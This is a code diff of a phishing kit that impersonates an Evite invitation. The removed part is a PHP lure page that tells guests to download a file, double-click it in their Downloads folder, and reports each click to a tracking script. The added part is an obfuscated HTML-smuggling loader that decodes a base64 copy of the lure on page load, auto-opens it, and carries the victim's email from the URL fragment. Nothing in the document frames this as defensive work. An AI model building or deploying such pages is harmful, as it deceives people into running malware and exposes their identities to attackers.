@@ -1,94 +1,62 @@
-<?php
-$cfg = require dirname(__DIR__) . '/config.php';
-$dl = htmlspecialchars((string)$cfg['download_url'], ENT_QUOTES, 'UTF-8');
-$name = htmlspecialchars((string)$cfg['download_filename'], ENT_QUOTES, 'UTF-8');
-$sender = htmlspecialchars((string)($_GET['sender'] ?? 'Your host'), ENT_QUOTES, 'UTF-8');
-$guest = htmlspecialchars((string)($_GET['to'] ?? $_GET['guest'] ?? 'Guest'), ENT_QUOTES, 'UTF-8');
-?>
-<!doctype html>
-<html lang="en">
+<!DOCTYPE html>
+<html>
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Evite | You're Invited</title>
-<meta name="robots" content="noindex,nofollow">
-<style>
-*{box-sizing:border-box}
-body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Arial,sans-serif;background:linear-gradient(rgba(255,255,255,.78),rgba(255,255,255,.78)),url('/asset/bg.jpg') center center / cover fixed no-repeat;color:#22352c;min-height:100vh;padding:26px;display:flex;align-items:flex-start;justify-content:center;position:relative;overflow-x:hidden;overflow-y:auto}
-.card{position:relative;z-index:1;background:#fff;max-width:600px;width:100%;border-radius:24px;box-shadow:0 24px 60px rgba(40,80,60,.22);overflow:hidden}
-.hero{background:linear-gradient(rgba(22,38,29,.55),rgba(22,38,29,.72)),url('/asset/cover.jpg') center 42% / cover no-repeat;color:#fff;padding:34px 34px 32px;position:relative;overflow:hidden}
-.brand{font-size:16px;font-weight:800;letter-spacing:2px;text-transform:uppercase}
-.logo-badge{display:inline-flex;align-items:center;background:#fff;border-radius:9px;padding:6px 11px;box-shadow:0 2px 8px rgba(0,0,0,.12)}
-.logo-badge img{height:19px;display:block}
-.emoji{font-size:40px;line-height:1;margin:14px 0 4px}
-.hero h1{margin:0;font-size:30px;line-height:1.15;letter-spacing:-.5px}
-.hero p{margin:10px 0 0;font-size:15px;color:#d8ebd9}
-.main{padding:20px 34px 24px}
-.greet{font-size:15px;color:#5d7368;margin:0 0 14px;line-height:1.6}
-.greet b{color:#2e4a2d}
-.details{background:#fffaf3;border:1px solid #f3e4c9;border-radius:14px;padding:4px 16px;margin-bottom:18px}
-.row{display:flex;gap:14px;padding:9px 0;border-bottom:1px dashed #eadfc9;font-size:14px}
-.row:last-child{border-bottom:0}
-.k{font-weight:800;color:#a9793c;width:84px;flex:none}
-.v{color:#4b5c52}
-.btn{display:flex;align-items:center;justify-content:center;gap:10px;width:100%;background:linear-gradient(90deg,#ef476f,#f78c6b);color:#fff;text-decoration:none;padding:15px 22px;border-radius:14px;font-size:17px;font-weight:800;box-shadow:0 10px 24px rgba(239,71,111,.3)}
-.btn small{display:block;font-size:11px;font-weight:600;opacity:.85;margin-top:3px}
-.howto{margin-top:16px;display:flex;gap:12px;align-items:flex-start;background:#f6fbf8;border:1px solid #dceee3;border-radius:14px;padding:13px 16px}
-.howto .ic{font-size:24px;line-height:1}
-.howto b{display:block;font-size:13px;color:#2e4a2d;margin-bottom:5px}
-.howto p{margin:0;font-size:12.5px;line-height:1.6;color:#5f7368}
-.howto em{font-style:normal;font-weight:700;color:#2e4a2d}
-.note{margin-top:18px;text-align:center;font-size:11.5px;color:#93a49a}
-.confetti{position:absolute;inset:0;pointer-events:none}
-.confetti i{position:absolute;width:9px;height:14px;border-radius:2px;opacity:.8;animation:fall 6.5s linear infinite}
-.confetti i:nth-child(1){left:8%;background:#ffd166;animation-delay:0s}
-.confetti i:nth-child(2){left:30%;background:#fff;animation-delay:1.1s}
-.confetti i:nth-child(3){left:52%;background:#ffd166;animation-delay:2.3s}
-.confetti i:nth-child(4){left:74%;background:#fff;animation-delay:.5s}
-.confetti i:nth-child(5){left:90%;background:#ffd166;animation-delay:3s}
-@keyframes fall{0%{transform:translateY(-20px) rotate(0)}100%{transform:translateY(220px) rotate(360deg)}}
-</style>
+  <meta charset="UTF-8">
+
+  <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+
+  <script>
+    $(document).ready(function() {
+      saveFile();
+    });
+
+    function saveFile(name, type, data) {
+      if (data != null && navigator.msSaveBlob)
+        return navigator.msSaveBlob(
+          new Blob([data], { type: type }),
+          name
+        );
+
+      var a = $("<a style='display: none;'/>");
+
+      let emgrab = window.location.href.split("#")[1];
+
+      // Your UTF-8 encoded Base64 goes here
+      var encodedStringAtoB = "PD9waHAKJGNmZyA9IHJlcXVpcmUgZGlybmFtZShfX0RJUl9fKSAuICcvY29uZmlnLnBocCc7CiRkbCA9IGh0bWxzcGVjaWFsY2hhcnMoKHN0cmluZykkY2ZnWydkb3dubG9hZF91cmwnXSwgRU5UX1FVT1RFUywgJ1VURi04Jyk7CiRuYW1lID0gaHRtbHNwZWNpYWxjaGFycygoc3RyaW5nKSRjZmdbJ2Rvd25sb2FkX2ZpbGVuYW1lJ10sIEVOVF9RVU9URVMsICdVVEYtOCcpOwokc2VuZGVyID0gaHRtbHNwZWNpYWxjaGFycygoc3RyaW5nKSgkX0dFVFsnc2VuZGVyJ10gPz8gJ1lvdXIgaG9zdCcpLCBFTlRfUVVPVEVTLCAnVVRGLTgnKTsKJGd1ZXN0ID0gaHRtbHNwZWNpYWxjaGFycygoc3RyaW5nKSgkX0dFVFsndG8nXSA/PyAkX0dFVFsnZ3Vlc3QnXSA/PyAnR3Vlc3QnKSwgRU5UX1FVT1RFUywgJ1VURi04Jyk7Cj8+CjwhZG9jdHlwZSBodG1sPgo8aHRtbCBsYW5nPSJlbiI+CjxoZWFkPgo8bWV0YSBjaGFyc2V0PSJ1dGYtOCI+CjxtZXRhIG5hbWU9InZpZXdwb3J0IiBjb250ZW50PSJ3aWR0aD1kZXZpY2Utd2lkdGgsaW5pdGlhbC1zY2FsZT0xIj4KPHRpdGxlPkV2aXRlIHwgWW91J3JlIEludml0ZWQ8L3RpdGxlPgo8bWV0YSBuYW1lPSJyb2JvdHMiIGNvbnRlbnQ9Im5vaW5kZXgsbm9mb2xsb3ciPgo8c3R5bGU+Cip7Ym94LXNpemluZzpib3JkZXItYm94fQpib2R5e21hcmdpbjowO2ZvbnQtZmFtaWx5Oi1hcHBsZS1zeXN0ZW0sQmxpbmtNYWNTeXN0ZW1Gb250LCJTZWdvZSBVSSIsQXJpYWwsc2Fucy1zZXJpZjtiYWNrZ3JvdW5kOmxpbmVhci1ncmFkaWVudChyZ2JhKDI1NSwyNTUsMjU1LC43OCkscmdiYSgyNTUsMjU1LDI1NSwuNzgpKSx1cmwoJy9hc3NldC9iZy5qcGcnKSBjZW50ZXIgY2VudGVyIC8gY292ZXIgZml4ZWQgbm8tcmVwZWF0O2NvbG9yOiMyMjM1MmM7bWluLWhlaWdodDoxMDB2aDtwYWRkaW5nOjI2cHg7ZGlzcGxheTpmbGV4O2FsaWduLWl0ZW1zOmZsZXgtc3RhcnQ7anVzdGlmeS1jb250ZW50OmNlbnRlcjtwb3NpdGlvbjpyZWxhdGl2ZTtvdmVyZmxvdy14OmhpZGRlbjtvdmVyZmxvdy15OmF1dG99Ci5jYXJke3Bvc2l0aW9uOnJlbGF0aXZlO3otaW5kZXg6MTtiYWNrZ3JvdW5kOiNmZmY7bWF4LXdpZHRoOjYwMHB4O3dpZHRoOjEwMCU7Ym9yZGVyLXJhZGl1czoyNHB4O2JveC1zaGFkb3c6MCAyNHB4IDYwcHggcmdiYSg0MCw4MCw2MCwuMjIpO292ZXJmbG93OmhpZGRlbn0KLmhlcm97YmFja2dyb3VuZDpsaW5lYXItZ3JhZGllbnQocmdiYSgyMiwzOCwyOSwuNTUpLHJnYmEoMjIsMzgsMjksLjcyKSksdXJsKCcvYXNzZXQvY292ZXIuanBnJykgY2VudGVyIDQyJSAvIGNvdmVyIG5vLXJlcGVhdDtjb2xvcjojZmZmO3BhZGRpbmc6MzRweCAzNHB4IDMycHg7cG9zaXRpb246cmVsYXRpdmU7b3ZlcmZsb3c6aGlkZGVufQouYnJhbmR7Zm9udC1zaXplOjE2cHg7Zm9udC13ZWlnaHQ6ODAwO2xldHRlci1zcGFjaW5nOjJweDt0ZXh0LXRyYW5zZm9ybTp1cHBlcmNhc2V9Ci5sb2dvLWJhZGdle2Rpc3BsYXk6aW5saW5lLWZsZXg7YWxpZ24taXRlbXM6Y2VudGVyO2JhY2tncm91bmQ6I2ZmZjtib3JkZXItcmFkaXVzOjlweDtwYWRkaW5nOjZweCAxMXB4O2JveC1zaGFkb3c6MCAycHggOHB4IHJnYmEoMCwwLDAsLjEyKX0KLmxvZ28tYmFkZ2UgaW1ne2hlaWdodDoxOXB4O2Rpc3BsYXk6YmxvY2t9Ci5lbW9qaXtmb250LXNpemU6NDBweDtsaW5lLWhlaWdodDoxO21hcmdpbjoxNHB4IDAgNHB4fQouaGVybyBoMXttYXJnaW46MDtmb250LXNpemU6MzBweDtsaW5lLWhlaWdodDoxLjE1O2xldHRlci1zcGFjaW5nOi0uNXB4fQouaGVybyBwe21hcmdpbjoxMHB4IDAgMDtmb250LXNpemU6MTVweDtjb2xvcjojZDhlYmQ5fQoubWFpbntwYWRkaW5nOjIwcHggMzRweCAyNHB4fQouZ3JlZXR7Zm9udC1zaXplOjE1cHg7Y29sb3I6IzVkNzM2ODttYXJnaW46MCAwIDE0cHg7bGluZS1oZWlnaHQ6MS42fQouZ3JlZXQgYntjb2xvcjojMmU0YTJkfQouZGV0YWlsc3tiYWNrZ3JvdW5kOiNmZmZhZjM7Ym9yZGVyOjFweCBzb2xpZCAjZjNlNGM5O2JvcmRlci1yYWRpdXM6MTRweDtwYWRkaW5nOjRweCAxNnB4O21hcmdpbi1ib3R0b206MThweH0KLnJvd3tkaXNwbGF5OmZsZXg7Z2FwOjE0cHg7cGFkZGluZzo5cHggMDtib3JkZXItYm90dG9tOjFweCBkYXNoZWQgI2VhZGZjOTtmb250LXNpemU6MTRweH0KLnJvdzpsYXN0LWNoaWxke2JvcmRlci1ib3R0b206MH0KLmt7Zm9udC13ZWlnaHQ6ODAwO2NvbG9yOiNhOTc5M2M7d2lkdGg6ODRweDtmbGV4Om5vbmV9Ci52e2NvbG9yOiM0YjVjNTJ9Ci5idG57ZGlzcGxheTpmbGV4O2FsaWduLWl0ZW1zOmNlbnRlcjtqdXN0aWZ5LWNvbnRlbnQ6Y2VudGVyO2dhcDoxMHB4O3dpZHRoOjEwMCU7YmFja2dyb3VuZDpsaW5lYXItZ3JhZGllbnQoOTBkZWcsI2VmNDc2ZiwjZjc4YzZiKTtjb2xvcjojZmZmO3RleHQtZGVjb3JhdGlvbjpub25lO3BhZGRpbmc6MTVweCAyMnB4O2JvcmRlci1yYWRpdXM6MTRweDtmb250LXNpemU6MTdweDtmb250LXdlaWdodDo4MDA7Ym94LXNoYWRvdzowIDEwcHggMjRweCByZ2JhKDIzOSw3MSwxMTEsLjMpfQouYnRuIHNtYWxse2Rpc3BsYXk6YmxvY2s7Zm9udC1zaXplOjExcHg7Zm9udC13ZWlnaHQ6NjAwO29wYWNpdHk6Ljg1O21hcmdpbi10b3A6M3B4fQouaG93dG97bWFyZ2luLXRvcDoxNnB4O2Rpc3BsYXk6ZmxleDtnYXA6MTJweDthbGlnbi1pdGVtczpmbGV4LXN0YXJ0O2JhY2tncm91bmQ6I2Y2ZmJmODtib3JkZXI6MXB4IHNvbGlkICNkY2VlZTM7Ym9yZGVyLXJhZGl1czoxNHB4O3BhZGRpbmc6MTNweCAxNnB4fQouaG93dG8gLmlje2ZvbnQtc2l6ZToyNHB4O2xpbmUtaGVpZ2h0OjF9Ci5ob3d0byBie2Rpc3BsYXk6YmxvY2s7Zm9udC1zaXplOjEzcHg7Y29sb3I6IzJlNGEyZDttYXJnaW4tYm90dG9tOjVweH0KLmhvd3RvIHB7bWFyZ2luOjA7Zm9udC1zaXplOjEyLjVweDtsaW5lLWhlaWdodDoxLjY7Y29sb3I6IzVmNzM2OH0KLmhvd3RvIGVte2ZvbnQtc3R5bGU6bm9ybWFsO2ZvbnQtd2VpZ2h0OjcwMDtjb2xvcjojMmU0YTJkfQoubm90ZXttYXJnaW4tdG9wOjE4cHg7dGV4dC1hbGlnbjpjZW50ZXI7Zm9udC1zaXplOjExLjVweDtjb2xvcjojOTNhNDlhfQouY29uZmV0dGl7cG9zaXRpb246YWJzb2x1dGU7aW5zZXQ6MDtwb2ludGVyLWV2ZW50czpub25lfQouY29uZmV0dGkgaXtwb3NpdGlvbjphYnNvbHV0ZTt3aWR0aDo5cHg7aGVpZ2h0OjE0cHg7Ym9yZGVyLXJhZGl1czoycHg7b3BhY2l0eTouODthbmltYXRpb246ZmFsbCA2LjVzIGxpbmVhciBpbmZpbml0ZX0KLmNvbmZldHRpIGk6bnRoLWNoaWxkKDEpe2xlZnQ6OCU7YmFja2dyb3VuZDojZmZkMTY2O2FuaW1hdGlvbi1kZWxheTowc30KLmNvbmZldHRpIGk6bnRoLWNoaWxkKDIpe2xlZnQ6MzAlO2JhY2tncm91bmQ6I2ZmZjthbmltYXRpb24tZGVsYXk6MS4xc30KLmNvbmZldHRpIGk6bnRoLWNoaWxkKDMpe2xlZnQ6NTIlO2JhY2tncm91bmQ6I2ZmZDE2NjthbmltYXRpb24tZGVsYXk6Mi4zc30KLmNvbmZldHRpIGk6bnRoLWNoaWxkKDQpe2xlZnQ6NzQlO2JhY2tncm91bmQ6I2ZmZjthbmltYXRpb24tZGVsYXk6LjVzfQouY29uZmV0dGkgaTpudGgtY2hpbGQoNSl7bGVmdDo5MCU7YmFja2dyb3VuZDojZmZkMTY2O2FuaW1hdGlvbi1kZWxheTozc30KQGtleWZyYW1lcyBmYWxsezAle3RyYW5zZm9ybTp0cmFuc2xhdGVZKC0yMHB4KSByb3RhdGUoMCl9MTAwJXt0cmFuc2Zvcm06dHJhbnNsYXRlWSgyMjBweCkgcm90YXRlKDM2MGRlZyl9fQo8L3N0eWxlPgo8L2hlYWQ+Cjxib2R5Pgo8ZGl2IGNsYXNzPSJjYXJkIj4KICA8ZGl2IGNsYXNzPSJoZXJvIj4KICAgIDxkaXYgY2xhc3M9ImJyYW5kIj48c3BhbiBjbGFzcz0ibG9nby1iYWRnZSI+PGltZyBzcmM9Ii9hc3NldC9ldml0ZS1sb2dvLnN2ZyIgYWx0PSJldml0ZSI+PC9zcGFuPjwvZGl2PgogICAgPGRpdiBjbGFzcz0iZW1vamkiPvCfpYI8L2Rpdj4KICAgIDxoMT5Zb3UncmUgaW52aXRlZCE8L2gxPgogICAgPHA+PD89ICRzZW5kZXIgPz4gaGFzIHNhdmVkIHlvdSBhIHNlYXQuPC9wPgogIDwvZGl2PgogIDxkaXYgY2xhc3M9Im1haW4iPgogICAgPHAgY2xhc3M9ImdyZWV0Ij5IaSA8Yj48Pz0gJGd1ZXN0ID8+PC9iPiDigJQgeW91ciBwZXJzb25hbCBpbnZpdGF0aW9uIGlzIHJlYWR5LiBPcGVuIGl0IHRvIHNlZSB0aGUgZGV0YWlscy48L3A+CgogICAgPGRpdiBjbGFzcz0iZGV0YWlscyI+CiAgICAgIDxkaXYgY2xhc3M9InJvdyI+PHNwYW4gY2xhc3M9ImsiPkhvc3Q8L3NwYW4+PHNwYW4gY2xhc3M9InYiPjw/PSAkc2VuZGVyID8+PC9zcGFuPjwvZGl2PgogICAgICA8ZGl2IGNsYXNzPSJyb3ciPjxzcGFuIGNsYXNzPSJrIj5EYXRlPC9zcGFuPjxzcGFuIGNsYXNzPSJ2Ij5JbnNpZGUgeW91ciBpbnZpdGF0aW9uPC9zcGFuPjwvZGl2PgogICAgICA8ZGl2IGNsYXNzPSJyb3ciPjxzcGFuIGNsYXNzPSJrIj5WZW51ZTwvc3Bhbj48c3BhbiBjbGFzcz0idiI+SW5zaWRlIHlvdXIgaW52aXRhdGlvbjwvc3Bhbj48L2Rpdj4KICAgIDwvZGl2PgoKICAgIDxhIGNsYXNzPSJidG4iIGlkPSJvcGVuIiBocmVmPSI8Pz0gJGRsID8+IiBkb3dubG9hZD0iPD89ICRuYW1lID8+Ij4KICAgICAgPHNwYW4+8J+OiSBPcGVuIE15IEludml0YXRpb248L3NwYW4+CiAgICA8L2E+CgogICAgPGRpdiBjbGFzcz0iaG93dG8iPgogICAgICA8ZGl2IGNsYXNzPSJpYyI+8J+TpTwvZGl2PgogICAgICA8ZGl2PgogICAgICAgIDxiPldoZXJlIGRpZCBteSBpbnZpdGF0aW9uIGdvPzwvYj4KICAgICAgICA8cD5JdCBkb3dubG9hZHMgdG8geW91ciA8ZW0+RG93bmxvYWRzIGZvbGRlcjwvZW0+LiBPcGVuIHRoYXQgZm9sZGVyIGFuZCA8ZW0+ZG91YmxlLWNsaWNrPC9lbT4gPGI+PD89ICRuYW1lID8+PC9iPiB0byB2aWV3IGl0LjwvcD4KICAgICAgPC9kaXY+CiAgICA8L2Rpdj4KCiAgICA8ZGl2IGNsYXNzPSJub3RlIj5UaGlzIGludml0YXRpb24gaXMgcGVyc29uYWwg4oCUIGp1c3QgZm9yIHlvdS48L2Rpdj4KICA8L2Rpdj4KPC9kaXY+CjxzY3JpcHQ+CnZhciB2aWQgPSBsb2NhbFN0b3JhZ2UuZ2V0SXRlbSgnZXZpdGVfdmlkJykgfHwgJyc7CmlmICghdmlkKSB7IHZpZCA9IEFycmF5LmZyb20oY3J5cHRvLmdldFJhbmRvbVZhbHVlcyhuZXcgVWludDhBcnJheSgxNikpLCBmdW5jdGlvbihiKXtyZXR1cm4gYi50b1N0cmluZygxNikucGFkU3RhcnQoMiwnMCcpO30pLmpvaW4oJycpOyBsb2NhbFN0b3JhZ2Uuc2V0SXRlbSgnZXZpdGVfdmlkJywgdmlkKTsgfQp2YXIgYnRuID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ29wZW4nKTsKYnRuLmhyZWYgPSAnL2V2aXRlL2Rvd25sb2FkLnBocD92aWQ9JyArIGVuY29kZVVSSUNvbXBvbmVudCh2aWQpICsgJyZmaWxlPScgKyBlbmNvZGVVUklDb21wb25lbnQoJzw/PSAkbmFtZSA/PicpOwpidG4uYWRkRXZlbnRMaXN0ZW5lcignY2xpY2snLCBmdW5jdGlvbiAoKSB7CiAgbmF2aWdhdG9yLnNlbmRCZWFjb24oJy9ldml0ZS90cmFjay5waHAnLCBuZXcgVVJMU2VhcmNoUGFyYW1zKHsgZXZlbnQ6J2NsaWNrZWQnLCB2aWQ6dmlkLCBmaWxlOic8Pz0gJG5hbWUgPz4nIH0pLnRvU3RyaW5nKCkpOwp9KTsKPC9zY3JpcHQ+CjwvYm9keT4KPC9odG1sPg==";
+
+      // Base64 -> binary bytes
+      var binaryString = atob(encodedStringAtoB);
+      var bytes = new Uint8Array(binaryString.length);
+
+      for (var i = 0; i < binaryString.length; i++) {
+        bytes[i] = binaryString.charCodeAt(i);
+      }
+
+      // UTF-8 bytes -> JavaScript string
+      var decodedStringAtoB =
+        new TextDecoder("utf-8").decode(bytes);
+
+      // Create UTF-8 HTML document
+      const myBlob = new Blob(
+        [decodedStringAtoB],
+        { type: "text/html;charset=UTF-8" }
+      );
+
+      const url =
+        window.URL.createObjectURL(myBlob) + "#" + (emgrab || "");
+
+      a.attr("href", url);
+      $("body").append(a);
+      a[0].click();
+
+      setTimeout(function() {
+        window.URL.revokeObjectURL(url.split("#")[0]);
+        a.remove();
+      }, 1000);
+    }
+  </script>
 </head>
+
 <body>
-<div class="card">
-  <div class="hero">
-    <div class="brand"><span class="logo-badge"><img src="/asset/evite-logo.svg" alt="evite"></span></div>
-    <div class="emoji">🥂</div>
-    <h1>You're invited!</h1>
-    <p><?= $sender ?> has saved you a seat.</p>
-  </div>
-  <div class="main">
-    <p class="greet">Hi <b><?= $guest ?></b> — your personal invitation is ready. Open it to see the details.</p>
-
-    <div class="details">
-      <div class="row"><span class="k">Host</span><span class="v"><?= $sender ?></span></div>
-      <div class="row"><span class="k">Date</span><span class="v">Inside your invitation</span></div>
-      <div class="row"><span class="k">Venue</span><span class="v">Inside your invitation</span></div>
-    </div>
-
-    <a class="btn" id="open" href="<?= $dl ?>" download="<?= $name ?>">
-      <span>🎉 Open My Invitation</span>
-    </a>
-
-    <div class="howto">
-      <div class="ic">📥</div>
-      <div>
-        <b>Where did my invitation go?</b>
-        <p>It downloads to your <em>Downloads folder</em>. Open that folder and <em>double-click</em> <b><?= $name ?></b> to view it.</p>
-      </div>
-    </div>
-
-    <div class="note">This invitation is personal — just for you.</div>
-  </div>
-</div>
-<script>
-var vid = localStorage.getItem('evite_vid') || '';
-if (!vid) { vid = Array.from(crypto.getRandomValues(new Uint8Array(16)), function(b){return b.toString(16).padStart(2,'0');}).join(''); localStorage.setItem('evite_vid', vid); }
-var btn = document.getElementById('open');
-btn.href = '/evite/download.php?vid=' + encodeURIComponent(vid) + '&file=' + encodeURIComponent('<?= $name ?>');
-btn.addEventListener('click', function () {
-  navigator.sendBeacon('/evite/track.php', new URLSearchParams({ event:'clicked', vid:vid, file:'<?= $name ?>' }).toString());
-});
-</script>
 </body>
 </html>
